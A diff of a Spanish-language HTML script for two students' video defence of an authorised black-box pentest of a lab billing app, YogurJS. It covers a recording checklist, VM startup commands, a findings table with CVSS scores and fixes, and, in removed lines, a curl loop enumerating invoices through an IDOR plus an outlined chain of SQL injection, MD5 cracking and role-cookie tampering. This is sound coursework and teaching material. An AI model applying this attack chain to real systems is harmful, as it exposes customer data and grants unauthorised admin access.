+        <span class="sc-num">ESCENA 8</span>
+        <span class="sc-time">13:15 – 15:00</span>
+        <span class="sc-title">Cierre de Defensa: Patrones Raíz y Puntos Clave de Evaluación</span>
+        <span class="who both">Daniel + Alejandro</span>
+      </div>
+      <div class="scene-body">
+        <div class="cue-grid">
+          <div class="cue">
+            <div class="clbl">🖥️ Qué mostrar en pantalla</div>
+            <b>1)</b> Diagrama de Cadena de Ataque (§8.2) y tabla de remediación (§10.2) del Informe Técnico.<br/>
+            <b>2)</b> Vista rápida del repositorio (<code>bitacora/</code>, <code>evidencias/</code>, <code>informes/</code>).
+          </div>
+          <div class="cue">
+            <div class="clbl">🎯 Qué debe quedar claro</div>
+            En formato video no hay Q&amp;A en vivo, por eso esta escena responde proactivamente las preguntas típicas del profesor: justificación de CVSS, por qué no son falsos positivos, diferencia entre workaround y solución permanente, y qué corregir primero.
+          </div>
+        </div>
+
+        <div class="turn dani">
+          <div class="turn-h">🎙️ Daniel cubre las preguntas técnicas clave</div>
+          <p class="say">«Para cerrar con rigor técnico, queremos anticipar tres puntos clave de nuestra evaluación:<br/><br/>
+          Primero, sobre la <em>calificación CVSS v3.1</em>: asignamos 9.1 a la inyección SQL porque es explotable por red, con baja complejidad y sin privilegios ni interacción de usuario, comprometiendo confidencialidad e integridad; dejamos Disponibilidad en <em>None (A:N)</em> porque las pruebas de denegación de servicio estaban fuera de alcance. Por su parte, MD5 sin sal tiene complejidad alta (<em>AC:H</em>, 5.9) porque depende de obtener previamente los hashes.<br/><br/>
+          Segundo, distinguimos en cada hallazgo el <em>workaround inmediato</em> —como bloquear caracteres peligrosos o ignorar la cookie <code>role</code>— de la <em>solución permanente</em> en arquitectura, que es usar consultas parametrizadas, middleware centralizado de autorización en Next.js y principio de mínimo privilegio en PostgreSQL.<br/><br/>
+          Y tercero, todos los hallazgos están respaldados con evidencia verificable en el repositorio: bitácora, capturas, sesión exportada de OWASP ZAP y el script determinista <code>poc_all.sh</code>.»</p>
+        </div>
+
+        <div class="turn ale">
+          <div class="turn-h">🎙️ Alejandro cierra el video</div>
+          <p class="say">«En resumen, casi todo lo que encontramos en YogurJS responde a tres causas raíz: <em>confiar en datos controlados por el cliente</em>, <em>no parametrizar entradas hacia la base de datos</em> y <em>gestionar credenciales con métodos obsoletos</em>. Nuestra recomendación final para la gerencia es no liberar la plataforma a producción hasta completar la Fase 1 de 72 horas y realizar una prueba de <em>re-testing</em> que certifique el paso a Semáforo Verde.<br/><br/>
+          Agradecemos mucho su atención, quedamos atentos a cualquier consulta o retroalimentación sobre cobertura de pruebas por parte del profesor y del equipo autor de YogurJS. ¡Muchas gracias!»</p>
+        </div>
+
+        <div class="rubric-tag">✅ <b>Rúbrica cubierta:</b> Criterio 7 (Dominio técnico y de negocio por ambos integrantes, cierre profesional dentro de los 15 minutos).</div>
+      </div>
+    </article>
+
+  </section>
+
+  <!-- =========================================================
+       PESTAÑA 2: PREPARACIÓN Y ARRANQUE DE LA CAJA
+       ========================================================= -->
+  <section class="view" id="v-prep">
+    <h2>Checklist antes de darle "Grabar"</h2>
+    <p class="sub">Verifiquen estos 6 puntos 10 minutos antes de iniciar la grabación (OBS, Zoom, Meet o Discord).</p>
+
+    <div class="chk-list">
+      <label class="chk-item"><input type="checkbox"/><div><b>1. Caja negra encendida y respondiendo HTTP 200:</b> verificar con <span class="inl">vagrant status</span> y <span class="inl">curl -sk -o /dev/null -w '%{http_code}\n' https://yogurjs.iti922.tusandbox.com/login</span>.</div></label>
+      <label class="chk-item"><input type="checkbox"/><div><b>2. Pestañas del navegador listas (en orden):</b> (a) <code>/login</code>, (b) <code>/api/products?q=Web</code>, (c) ventana privada para <code>/api/invoices/1</code>, (d) <code>evidencias/burp_zap/reporte_zap.html</code>, (e) <code>informes/informe_tecnico.html</code> y <code>informes/informe_ejecutivo.html</code> (donde los diagramas Mermaid y colores se ven limpios).</div></label>
+      <label class="chk-item"><input type="checkbox"/><div><b>3. Terminal legible para video:</b> fuente tamaño 18–20 pt, fondo oscuro limpio, ubicada en <code>~/Documents/PROYECTO2_SEGURIDAD</code>. Hacer <code>clear</code> antes de empezar.</div></label>
+      <label class="chk-item"><input type="checkbox"/><div><b>4. Prueba de audio de ambos:</b> verificar que la voz de Daniel y la de Alejandro tengan volumen parejo y sin eco antes de grabar los 15 minutos.</div></label>
+      <label class="chk-item"><input type="checkbox"/><div><b>5. Transiciones ensayadas:</b> decidir quién comparte pantalla (recomendado: Daniel comparte pantalla toda la grabación y va cambiando a las pestañas que narra Alejandro, para evitar cortes lentos de "dejá de compartir / compartí vos").</div></label>
+      <label class="chk-item"><input type="checkbox"/><div><b>6. Plan B por si algo falla en vivo:</b> tener abiertas las evidencias <code>evidencias/tool_outputs/poc_all_output.txt</code> y <code>evidencias/screenshots/</code>.</div></label>
     </div>
 
-    <!-- ================= ALEJANDRO ================= -->
-    <div class="person ale">
-      <div class="person-head">
-        <div class="avatar">A</div>
-        <div><div class="nm">Alejandro Cordero</div><div class="rl">Negocio · contexto · impacto</div></div>
-      </div>
-      <div class="person-body">
+    <h2>Paso 0 — Comandos de arranque de la caja negra</h2>
+    <div class="action-box">
+<span class="c"># 1. Ir a la carpeta del proyecto y comprobar estado</span>
+<span class="p">$</span> cd ~/Documents/PROYECTO2_SEGURIDAD
+<span class="p">$</span> vagrant status
 
-        <div class="moment">
-          <div class="mh"><span class="clk">0:00–1:30</span><span class="mt">Apertura: contexto, alcance y reglas (abre la defensa)</span></div>
-          <p class="say">Buenas. Somos Daniel y Alejandro. Hicimos una auditoría de <em>caja negra</em> sobre <em>YogurJS</em>, una app de facturación con roles para pequeñas empresas: partimos <em>sin código, sin credenciales y sin acceso al servidor</em>, solo con la URL, como un atacante externo. Nos ceñimos al alcance autorizado —únicamente <em>yogurjs.iti922.tusandbox.com</em>, sin tocar las otras apps ni la infraestructura— y todas las pruebas fueron de <em>solo lectura</em>. Ahora lo mostramos atacando la página en vivo.</p>
-          <p class="mini"><b>Mostrás:</b> la pantalla de <span class="inl">/login</span> de YogurJS en el navegador. Luego cedés a Daniel.</p>
-        </div>
+<span class="c"># 2. Si está apagada, levantarla y esperar 1-3 minutos</span>
+<span class="p">$</span> vagrant up
 
-        <div class="moment">
-          <div class="mh"><span class="clk">7:00–11:00</span><span class="mt">Demo — Acto 2: el impacto — los datos ya estaban expuestos sin login</span></div>
-
-          <div class="do">
-            <div class="lbl"><span class="vln">VULN-03 · A01</span> Paso 6 — La facturación estaba expuesta sin login</div>
-            <pre class="term"><span class="p">$</span> for i in 1 2 3 4 5; do echo -n "factura $i: "; curl -sk "$B/api/invoices/$i" \
-  | grep -oE '"client_name":"[^"]*"|"total":[0-9.]+' | tr '\n' ' '; echo; done
-<span class="o">factura 1: "client_name":"Soda La Esquina"     "total":237.3</span>
-<span class="o">factura 2: "client_name":"Ferreteria El Clavo"  "total":203.4</span></pre>
-            <div class="exp">
-              <div class="row"><div class="k donde">Dónde</div><div class="v">Contra <code>/api/invoices/{id}</code>, el endpoint de facturas. <b>Vuelvo a ser anónimo</b> (sin cookie ni sesión) a propósito, para mostrar que esto ni siquiera necesita la SQLi ni la clave: funciona por sí solo.</div></div>
-              <div class="row"><div class="k como">Cómo</div><div class="v">Un bucle <code>for i in 1 2 3 4 5</code> que pide las facturas con <code>id</code> 1 a 5, una tras otra. De cada respuesta, <code>grep -oE '…'</code> extrae solo el <b>nombre del cliente</b> y el <b>total</b>; <code>tr '\n' ' '</code> los pone en una línea para leerlos fácil.</div></div>
-              <div class="row"><div class="k porque">Por qué</div><div class="v">El endpoint <b>no pide sesión ni verifica que la factura sea tuya</b>, y los <code>id</code> son <b>secuenciales</b> (1, 2, 3…): eso es <b>IDOR</b> (<b>VULN-03</b>). Solo incrementando el número enumero las facturas de <b>todos</b> los clientes. Es la fuga de datos que cierra la demostración de impacto.</div></div>
-            </div>
-            <p class="mini say-line"><b>Digo (cierre):</b> «Sin credenciales enumero las facturas de todos los clientes. Para una pyme esto es fuga de datos —riesgo legal bajo la <b>Ley 8968</b>—, fraude contable y pérdida de confianza. Pero las correcciones prioritarias son de bajo esfuerzo: se aplican en 24–72 horas.»</p>
-          </div>
-        </div>
-
-        <div class="qbox">
-          <div class="qt">Preguntas que respondo yo (Alejandro)</div>
-          <div class="qi"><span class="q">Es un laboratorio, ¿por qué le importaría a una empresa?</span> <span class="a">La clase de falla es la de un ataque real: fuga de datos de clientes (Ley 8968 / PRODHAB), manipulación de facturas (fraude) y daño reputacional. Un anónimo logra todo en minutos.</span></div>
-          <div class="qi"><span class="q">¿Diferencia entre workaround y solución permanente?</span> <span class="a">El workaround contiene el riesgo ya, sin rediseñar (p.ej. rechazar <code>'</code>, <code>--</code>, <code>UNION</code>). La permanente quita la causa raíz (consultas parametrizadas, quitar la cookie <code>role</code>, bcrypt/Argon2).</span></div>
-          <div class="qi"><span class="q">Si arreglan una sola cosa primero, ¿cuál?</span> <span class="a">La inyección SQL (VULN-01): abre toda la cadena. En paralelo, eliminar la cookie <code>role</code> (VULN-02): esfuerzo bajo, impacto crítico.</span></div>
-          <div class="qi"><span class="q">[Grupo autor] Hay una vuln que no reportaron.</span> <span class="a">Agradecer sin ponerse a la defensiva: «Gracias, lo anotamos; priorizamos la cadena crítica sin autenticación. Buena retroalimentación de cobertura.»</span></div>
-        </div>
-      </div>
+<span class="c"># 3. Verificar conectividad y HTTP 200</span>
+<span class="p">$</span> ping -c 2 192.168.56.80
+<span class="p">$</span> curl -sk -o /dev/null -w 'HTTP %{http_code}\n' https://yogurjs.iti922.tusandbox.com/login
+<span class="o">HTTP 200</span>
     </div>
 
-    <div class="note red">
-      <b>Si falla la demo (ambos).</b> Cae la red → abrir <span class="inl">poc_all_output.txt</span> y las capturas de <span class="inl">evidencias/screenshots/</span>. Un comando falla → correr el respaldo completo <span class="inl">bash evidencias/poc_scripts/poc_all.sh</span>. Se acaba el tiempo → con los pasos 1–2 + el paso 6 ya se cumple el requisito de la defensa (≥2 hallazgos + cadena).
+    <div class="note amber">
+      <b>Tip de grabación:</b> Si quieren mostrar la caja "recién levantada" sin perder 3 minutos esperando a Docker en el video, levántenla antes, comprueben que da <code>HTTP 200</code> y muestren <code>vagrant status</code> + el <code>curl</code> de verificación al inicio de la Escena 3 (o hagan un corte limpio en edición).
     </div>
   </section>
 
   <!-- =========================================================
-       PESTAÑA 2 — CONOCIMIENTO DEL PROYECTO
+       PESTAÑA 3: RESUMEN TÉCNICO Y PREGUNTAS CLAVE
        ========================================================= -->
-  <section class="view" id="v-saber" data-print="PESTAÑA 2 — Lo que debo saber">
-
-    <h2>De qué trata el proyecto</h2>
-    <p class="sub">Lo mínimo que tenés que poder explicar con tus palabras.</p>
-    <p class="par">Hicimos una <b>auditoría de seguridad de caja negra</b> (pentesting) sobre <b>YogurJS</b>, una aplicación web de <b>facturación con roles de usuario</b> para pymes. «Caja negra» significa que actuamos como consultores externos <b>sin el código fuente, sin credenciales iniciales y sin acceso al servidor</b>: solo teníamos la URL y el giro del negocio. El objetivo era encontrar, explotar y documentar vulnerabilidades, medir su impacto y recomendar cómo corregirlas. El trabajo terminó en <b>dos informes</b> (técnico y ejecutivo) y esta <b>defensa</b>.</p>
-
-    <div class="note blue">
-      <b>El resultado en una frase:</b> confirmamos <b>6 vulnerabilidades reales en 5 categorías distintas</b> del OWASP Top 10:2025 y demostramos una <b>cadena de ataque</b> que lleva de un atacante anónimo a tomar el control administrativo total de la aplicación.
-    </div>
-
-    <h2>El entorno de pruebas</h2>
-    <p class="par">La aplicación corre dentro de la «caja negra», una VM entregada por el profesor para <b>VirtualBox + Vagrant</b> (<span class="inl">vagrant up</span>). Corre como <span class="inl">iti922-cajanegra</span> en la red host-only <span class="inl">192.168.56.0/24</span> y la app responde en <span class="inl">https://yogurjs.iti922.tusandbox.com</span> (que resuelve a 192.168.56.80). Esto es parte de <i>nuestro</i> entorno de ataque; no cambia nada de la aplicación auditada. Los comandos para encenderla están en la pestaña 1 (Paso 0).</p>
-
-    <h2>Metodología que seguimos</h2>
-    <div class="kgrid">
-      <div class="kcard">
-        <h4>🧭 PTES — el proceso (7 fases)</h4>
-        <ul>
-          <li><b>1. Pre-engagement:</b> alcance y reglas.</li>
-          <li><b>2. Intelligence Gathering:</b> mapear la app, tecnologías, puntos de entrada.</li>
-          <li><b>3. Threat Modeling:</b> activos y amenazas probables.</li>
-          <li><b>4. Vulnerability Analysis:</b> probar cada funcionalidad.</li>
-          <li><b>5. Exploitation:</b> confirmar con PoC reproducible.</li>
-          <li><b>6. Post-Exploitation:</b> escalamiento, datos, cadenas.</li>
-          <li><b>7. Reporting:</b> CVSS, remediación e informes.</li>
-        </ul>
-      </div>
-      <div class="kcard">
-        <h4>📏 Los estándares de clasificación</h4>
-        <p><b>OWASP WSTG v4.2</b> — la guía de <i>cómo probar</i> cada categoría (los códigos <span class="inl">WSTG-INPV-05</span>, <span class="inl">WSTG-AUTHZ-04</span>, etc.).</p>
-        <p style="margin-top:8px;"><b>OWASP Top 10:2025</b> — en qué <i>categoría de riesgo</i> cae cada hallazgo (A01, A02…).</p>
-        <p style="margin-top:8px;"><b>CWE</b> — el tipo técnico exacto de la debilidad (<span class="inl">CWE-89</span> = SQLi).</p>
-        <p style="margin-top:8px;"><b>CVSS v3.1</b> — la nota de 0 a 10 que mide la gravedad, con su «vector».</p>
-      </div>
-    </div>
-
-    <h2>El stack que descubrimos</h2>
+  <section class="view" id="v-ref">
+    <h2>Tabla rápida de los 6 hallazgos (para tener a mano)</h2>
     <table class="t">
-      <thead><tr><th>Capa</th><th>Qué es</th><th>Cómo lo supimos</th></tr></thead>
+      <thead>
+        <tr><th>ID</th><th>Vulnerabilidad</th><th>OWASP Top 10:2025</th><th>CWE</th><th>CVSS v3.1</th><th>Remediación Permanente</th></tr>
+      </thead>
       <tbody>
-        <tr><td><b>Proxy</b></td><td><code>nginx</code> (puertos 80/443, HTTPS con TLS de Let's Encrypt)</td><td>Nmap + cabeceras HTTP</td></tr>
-        <tr><td><b>App</b></td><td><code>Next.js</code> (App Router, React Server Components, Server Actions, Turbopack)</td><td>Cabecera <code>X-Powered-By</code> y cabeceras <code>rsc</code></td></tr>
-        <tr><td><b>Base de datos</b></td><td><code>PostgreSQL 17.12</code>, base <code>yogur</code></td><td>Confirmado explotando la SQLi (VULN-01)</td></tr>
+        <tr><td><b>VULN-01</b></td><td>Inyección SQL sin autenticación (<code>/api/products?q=</code>)</td><td>A05 Injection</td><td>CWE-89</td><td class="sev-c">9.1 Crítica</td><td>Consultas parametrizadas + mínimo privilegio en BD</td></tr>
+        <tr><td><b>VULN-02</b></td><td>Escalada de privilegios por cookie <code>role</code> (<code>/users</code>)</td><td>A01 Broken Access Control</td><td>CWE-602</td><td class="sev-h">8.1 Alta</td><td>Derivar rol en servidor desde la sesión; eliminar cookie <code>role</code></td></tr>
+        <tr><td><b>VULN-03</b></td><td>IDOR / falta de autenticación en facturas (<code>/api/invoices/{id}</code>)</td><td>A01 Broken Access Control</td><td>CWE-639</td><td class="sev-h">7.5 Alta</td><td>Exigir sesión, validar propiedad y usar UUID</td></tr>
+        <tr><td><b>VULN-04</b></td><td>Contraseñas en MD5 sin sal (tabla <code>users</code>)</td><td>A04 Cryptographic Failures</td><td>CWE-916</td><td class="sev-m">5.9 Media</td><td>Migrar a Argon2/bcrypt + forzar cambio de contraseñas</td></tr>
+        <tr><td><b>VULN-05</b></td><td>Fuga de <code>password_hash</code> y enumeración (<code>/api/login</code>)</td><td>A07 Authentication Failures</td><td>CWE-204</td><td class="sev-m">5.3 Media</td><td>Mensaje genérico, no devolver hash y aplicar rate limiting</td></tr>
+        <tr><td><b>VULN-06</b></td><td>Eco de consulta SQL cruda (<code>/api/products</code>)</td><td>A02 Security Misconfiguration</td><td>CWE-209</td><td class="sev-m">5.3 Media</td><td>Quitar salida de depuración en producción</td></tr>
       </tbody>
     </table>
 
-    <h2>Las 6 vulnerabilidades (esto es el corazón)</h2>
-    <p class="sub">Para cada una: qué es, dónde está, cómo se explota y cómo se arregla.</p>
-
-    <div class="vuln">
-      <div class="vuln-h"><span class="id">VULN-01</span><span class="nm">Inyección SQL sin autenticación</span><span class="badge">A05 · CWE-89</span><span class="cvss sev-c">9.1 Crítica</span></div>
-      <div class="vuln-b"><dl>
-        <dt>Dónde</dt><dd><code>GET /api/products?q=</code></dd>
-        <dt>Qué pasa</dt><dd>El texto de búsqueda <code>q</code> se concatena directo en la consulta SQL sin parametrizar. Se puede cerrar la cadena e inyectar <code>UNION SELECT</code> para leer cualquier tabla (<code>users</code>, <code>clients</code>, <code>invoices</code>).</dd>
-        <dt>Impacto</dt><dd>Lectura total de la base de datos, sin login. Confirmado en vivo: <code>PostgreSQL 17.12</code>, base <code>yogur</code>, y volcado de la tabla <code>users</code> (correos, roles y hashes). Es la raíz de toda la cadena.</dd>
-        <dt>Arreglo</dt><dd>Consultas parametrizadas (<i>prepared statements</i>) + mínimo privilegio del usuario de BD.</dd>
-      </dl></div>
-    </div>
-
-    <div class="vuln">
-      <div class="vuln-h"><span class="id">VULN-02</span><span class="nm">Escalada de privilegios por cookie de rol</span><span class="badge">A01 · CWE-602</span><span class="cvss sev-h">8.1 Alta</span></div>
-      <div class="vuln-b"><dl>
-        <dt>Dónde</dt><dd><code>/users</code> (cookie <code>role</code>)</dd>
-        <dt>Qué pasa</dt><dd>El rol viaja en una cookie de texto plano (<code>role</code>), sin firma y sin <code>HttpOnly</code>, separada de la cookie de sesión. El servidor confía en ese valor enviado por el cliente en vez de derivarlo de la sesión.</dd>
-        <dt>Impacto</dt><dd>Confirmado: con la cuenta <code>viewer:viewer</code>, pedir <code>/users</code> con <code>role=viewer</code> → <code>307</code> (denegado); con la <b>misma sesión</b> y solo cambiar a <code>role=admin</code> → <code>200</code> (entra al panel de administración). Rompe por completo el RBAC.</dd>
-        <dt>Arreglo</dt><dd>Derivar el rol desde la sesión en el servidor; eliminar la cookie <code>role</code>; autorización central.</dd>
-      </dl></div>
-    </div>
-
-    <div class="vuln">
-      <div class="vuln-h"><span class="id">VULN-03</span><span class="nm">IDOR / falta de autenticación en facturas</span><span class="badge">A01 · CWE-639</span><span class="cvss sev-h">7.5 Alta</span></div>
-      <div class="vuln-b"><dl>
-        <dt>Dónde</dt><dd><code>GET /api/invoices/{id}</code></dd>
-        <dt>Qué pasa</dt><dd>Devuelve la factura por <code>id</code> sin pedir sesión ni verificar que sea tuya. Los IDs son secuenciales (1, 2, 3…).</dd>
-        <dt>Impacto</dt><dd>Cualquiera enumera y lee las facturas de todos los clientes (nombre y monto).</dd>
-        <dt>Arreglo</dt><dd>Exigir sesión + verificar propiedad del recurso; usar IDs no predecibles (UUID).</dd>
-      </dl></div>
-    </div>
-
-    <div class="vuln">
-      <div class="vuln-h"><span class="id">VULN-04</span><span class="nm">Contraseñas en MD5 sin sal</span><span class="badge">A04 · CWE-916</span><span class="cvss sev-m">5.9 Media</span></div>
-      <div class="vuln-b"><dl>
-        <dt>Dónde</dt><dd>Tabla <code>users</code>, campo <code>password_hash</code></dd>
-        <dt>Qué pasa</dt><dd>MD5 es rápido y sin sal: los hashes se revierten con diccionario o rainbow tables al instante.</dd>
-        <dt>Impacto</dt><dd>Obtenidos los hashes (vía VULN-01), se recuperan las contraseñas reales de inmediato (<code>admin:admin</code>…).</dd>
-        <dt>Arreglo</dt><dd>bcrypt, scrypt o Argon2 con factor de trabajo; forzar reset de contraseñas.</dd>
-      </dl></div>
-    </div>
-
-    <div class="vuln">
-      <div class="vuln-h"><span class="id">VULN-05</span><span class="nm">Fuga de hash y enumeración de usuarios</span><span class="badge">A07 · CWE-204</span><span class="cvss sev-m">5.3 Media</span></div>
-      <div class="vuln-b"><dl>
-        <dt>Dónde</dt><dd><code>POST /api/login</code></dd>
-        <dt>Qué pasa</dt><dd>Un usuario inexistente responde <code>401 {"error":"No such user"}</code> —distinto de una contraseña incorrecta—, lo que permite <b>enumerar</b> qué cuentas existen; y un login exitoso <b>devuelve el <code>password_hash</code></b> dentro del JSON de respuesta.</dd>
-        <dt>Impacto</dt><dd>Se descubren correos válidos (p. ej. <code>admin@yogur.test</code>) y se filtra material de credenciales directo al cliente.</dd>
-        <dt>Arreglo</dt><dd>Mensaje de error genérico, nunca devolver el hash, rate limiting.</dd>
-      </dl></div>
-    </div>
-
-    <div class="vuln">
-      <div class="vuln-h"><span class="id">VULN-06</span><span class="nm">Eco de la consulta SQL cruda</span><span class="badge">A02 · CWE-209</span><span class="cvss sev-m">5.3 Media</span></div>
-      <div class="vuln-b"><dl>
-        <dt>Dónde</dt><dd><code>GET /api/products</code> (campo <code>query</code> de la respuesta)</dd>
-        <dt>Qué pasa</dt><dd>La respuesta incluye la sentencia SQL completa que ejecuta el servidor.</dd>
-        <dt>Impacto</dt><dd>Revela la estructura de la BD y confirma el punto de inyección: facilita VULN-01.</dd>
-        <dt>Arreglo</dt><dd>Quitar la salida de depuración en producción; no devolver detalles internos al cliente.</dd>
-      </dl></div>
-    </div>
-
-    <h2>La cadena de ataque</h2>
-    <p class="sub">Esto es lo que más valora el profesor: cómo los hallazgos se conectan. Menos de 10 minutos de anónimo a admin.</p>
-    <ol class="chain">
-      <li><b>Reconocimiento:</b> <code>/api/products</code> me revela su propia consulta SQL <b>(VULN-06)</b>.</li>
-      <li><b>Inyección:</b> un <code>UNION SELECT</code> vuelca la tabla <code>users</code> con hashes y roles <b>(VULN-01)</b>.</li>
-      <li><b>Crackeo:</b> los hashes MD5 sin sal se revierten → <code>admin:admin</code> <b>(VULN-04)</b>.</li>
-      <li><b>Acceso:</b> entro como admin —o directamente manipulo la cookie <code>role=admin</code> desde un viewer— <b>(VULN-02 / VULN-05)</b>.</li>
-      <li><b>Control total:</b> panel <code>/users</code> y facturas de todos los clientes <b>(VULN-03)</b>.</li>
-    </ol>
-
-    <h2>Qué contiene el repositorio (dónde está cada cosa)</h2>
-    <table class="t">
-      <thead><tr><th>Ruta</th><th>Qué es</th></tr></thead>
-      <tbody>
-        <tr><td><code>informes/informe_tecnico.pdf</code> (y .md)</td><td>Informe técnico completo, 11 secciones, las 6 fichas de vulnerabilidad con PoC. <b>50%</b> de la nota.</td></tr>
-        <tr><td><code>informes/informe_ejecutivo.pdf</code> (y .md)</td><td>Informe para gerencia: riesgos de negocio, semáforo, matriz. <b>30%</b>.</td></tr>
-        <tr><td><code>bitacora/lab_notebook.md</code></td><td>Bitácora con fecha/hora de cada prueba, incluidas las que fallaron. Evidencia de caja negra.</td></tr>
-        <tr><td><code>evidencias/screenshots/</code></td><td>Capturas con la URL visible de cada hallazgo.</td></tr>
-        <tr><td><code>evidencias/poc_scripts/poc_all.sh</code></td><td>Script que reproduce los 6 hallazgos de forma determinista (respaldo de la demo).</td></tr>
-        <tr><td><code>evidencias/tool_outputs/</code></td><td>Salidas: <code>nmap_scan.txt</code>, <code>poc_all_output.txt</code>, dumps SQL.</td></tr>
-      </tbody>
-    </table>
-
-    <h2>Conceptos que debo poder definir en una frase</h2>
+    <h2>Reparto equilibrado de tiempo (15 minutos)</h2>
     <div class="kgrid">
       <div class="kcard">
-        <h4>🔑 Técnicos</h4>
+        <h3>🔵 Daniel Saborio (~7.5 min)</h3>
         <ul>
-          <li><b>SQL Injection:</b> meter SQL en una entrada que no se filtra, para leer/alterar la base.</li>
-          <li><b>IDOR:</b> acceder a un recurso de otro cambiando su identificador, sin control de propiedad.</li>
-          <li><b>Escalada de privilegios:</b> pasar de un rol bajo a uno con más permisos (viewer → admin).</li>
-          <li><b>Enumeración de usuarios:</b> deducir qué cuentas existen por diferencias en las respuestas.</li>
-          <li><b>MD5 sin sal:</b> hashing rápido y reversible; inseguro para contraseñas.</li>
-          <li><b>RBAC:</b> control de acceso basado en roles.</li>
+          <li><b>Escena 2 (1:45):</b> Metodología PTES/WSTG, herramientas (Nmap, DevTools, ZAP) y postura.</li>
+          <li><b>Escena 3 (1:30):</b> Reconocimiento en vivo y descubrimiento de rutas en chunks JS.</li>
+          <li><b>Escena 4 (2:45):</b> Demo cadena VULN-06 → VULN-01 → VULN-04.</li>
+          <li><b>Escena 5 (1:15):</b> Demo VULN-05 y escalada por cookie VULN-02.</li>
+          <li><b>Escena 8 (0:55):</b> Cierre técnico (CVSS, workaround vs permanente, evidencias).</li>
         </ul>
       </div>
       <div class="kcard">
-        <h4>📊 De clasificación y riesgo</h4>
+        <h3>🟢 Alejandro Cordero (~7.5 min)</h3>
         <ul>
-          <li><b>CVSS:</b> nota 0–10 de severidad; su «vector» explica por qué (AV, AC, PR, UI, C, I, A).</li>
-          <li><b>CWE:</b> catálogo del tipo exacto de debilidad.</li>
-          <li><b>OWASP Top 10:</b> las 10 categorías de riesgo web más comunes.</li>
-          <li><b>WSTG:</b> guía OWASP de cómo ejecutar cada prueba.</li>
-          <li><b>Workaround vs. permanente:</b> contener el riesgo ya vs. eliminar la causa raíz.</li>
-          <li><b>PoC:</b> prueba de concepto reproducible que demuestra el hallazgo.</li>
+          <li><b>Escena 1 (1:45):</b> Apertura, caja negra, alcance y reglas de engagement.</li>
+          <li><b>Escena 5 (0:45):</b> Impacto operativo de la escalada de privilegios.</li>
+          <li><b>Escena 6 (1:45):</b> Demo en vivo de VULN-03 (IDOR en facturas sin sesión).</li>
+          <li><b>Escena 7 (1:45):</b> Riesgos de negocio (Ley 8968), semáforo y plan de acción.</li>
+          <li><b>Escena 8 (0:50):</b> Las 3 causas raíz, recomendación final y despedida.</li>
         </ul>
       </div>
-    </div>
-
-    <div class="note blue">
-      <b>Las 3 ideas de fondo</b> que explican casi todo lo que encontramos: (1) la app <b>confía en el cliente</b> (cookie de rol, controles solo en la interfaz); (2) <b>no valida ni parametriza</b> las entradas (SQLi, eco de query); (3) <b>gestiona mal las credenciales</b> (MD5, hash filtrado). Si entendés estas tres, podés responder casi cualquier pregunta.
     </div>
   </section>
 
   <div class="footer">
-    Defensa Proyecto 2 ITI-922 · YogurJS — Daniel Saborio &amp; Alejandro Cordero · UTN · Laboratorio autorizado · Imprimible A4 (Ctrl/Cmd + P)
+    Guion de Video de Defensa · ITI-922 Proyecto 2 · YogurJS — Daniel Saborio &amp; Alejandro Cordero · UTN
   </div>
-
 </div>
 
 <script>
-  document.querySelectorAll('.tab').forEach(t=>{
-    t.addEventListener('click',()=>{
-      document.querySelectorAll('.tab').forEach(x=>x.classList.remove('active'));
-      document.querySelectorAll('.view').forEach(v=>v.classList.remove('active'));
+  // Pestañas
+  document.querySelectorAll('.tab').forEach(t => {
+    t.addEventListener('click', () => {
+      document.querySelectorAll('.tab').forEach(x => x.classList.remove('active'));
+      document.querySelectorAll('.view').forEach(v => v.classList.remove('active'));
       t.classList.add('active');
       document.getElementById(t.dataset.view).classList.add('active');
-      window.scrollTo({top:0,behavior:'smooth'});
+      window.scrollTo({ top: 0, behavior: 'smooth' });
     });
+  });
+
+  // Filtros por expositor
+  document.querySelectorAll('.fbtn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('.fbtn').forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+      const f = btn.dataset.filter;
+      document.querySelectorAll('.scene').forEach(sc => {
+        const owner = sc.dataset.owner;
+        if (f === 'all' || owner === f || (f !== 'both' && owner === 'both')) {
+          sc.classList.remove('hidden');
+        } else {
+          sc.classList.add('hidden');
+        }
+      });
+    });
+  });
+
+  // Cronómetro de ensayo
+  let secs = 0, timer = null;
+  const clk = document.getElementById('clk');
+  const btnStart = document.getElementById('t-start');
+  const fmt = s => String(Math.floor(s / 60)).padStart(2, '0') + ':' + String(s % 60).padStart(2, '0');
+  btnStart.addEventListener('click', () => {
+    if (timer) {
+      clearInterval(timer); timer = null; btnStart.textContent = '▶ Reanudar';
+    } else {
+      timer = setInterval(() => { secs++; clk.textContent = fmt(secs); }, 1000);
+      btnStart.textContent = '⏸ Pausar';
+    }
+  });
+  document.getElementById('t-reset').addEventListener('click', () => {
+    clearInterval(timer); timer = null; secs = 0; clk.textContent = '00:00'; btnStart.textContent = '▶ Iniciar';
   });
 </script>
 </body>
